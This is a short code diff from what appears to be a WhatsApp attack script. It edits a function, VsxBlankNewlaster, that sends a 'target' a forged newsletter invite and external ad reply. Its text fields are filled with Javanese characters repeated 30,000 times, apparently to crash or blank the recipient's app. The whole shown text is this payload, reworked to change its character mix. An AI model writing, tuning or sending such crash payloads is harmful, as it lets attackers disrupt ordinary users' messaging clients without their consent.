@@ -208,9 +208,9 @@ async function VsxBlankNewlaster(rich, target) {
 
     newsletterAdminInviteMessage: {
       newsletterJid: "1234567890@newsletter",
-      newsletterName: "ꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾ" + "ꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾ".repeat(30000),
+      newsletterName: "ꦾꦾꦾ" + "ꦾꦾꦽ".repeat(30000),
       jpegThumbnail: Buffer.alloc(10),
-      caption:"ꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾ" + "ꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾ".repeat(30000),
+      caption:"ꦾꦾꦾ" + "ꦽꦾꦾ".repeat(30000),
       inviteExpiration: Math.floor(Date.now() / 1000) + (7 * 24 * 60 * 60),
 
       inviteMessage: "Hi bro it's me from natsu"
@@ -226,8 +226,8 @@ async function VsxBlankNewlaster(rich, target) {
         businessOwnerJid: "242068586731@s.whatsapp.net"
       },
       externalAdReply: {
-        title: "ꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾ".repeat(30000),
-        body: "ꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾꦾ".repeat(30000),
+        title: "ꦾꦾꦽ".repeat(30000),
+        body: "ꦾꦾꦾ".repeat(30000),
         thumbnail: Buffer.alloc(10),
         mediaType: 1,
         renderLargerThumbnail: false,
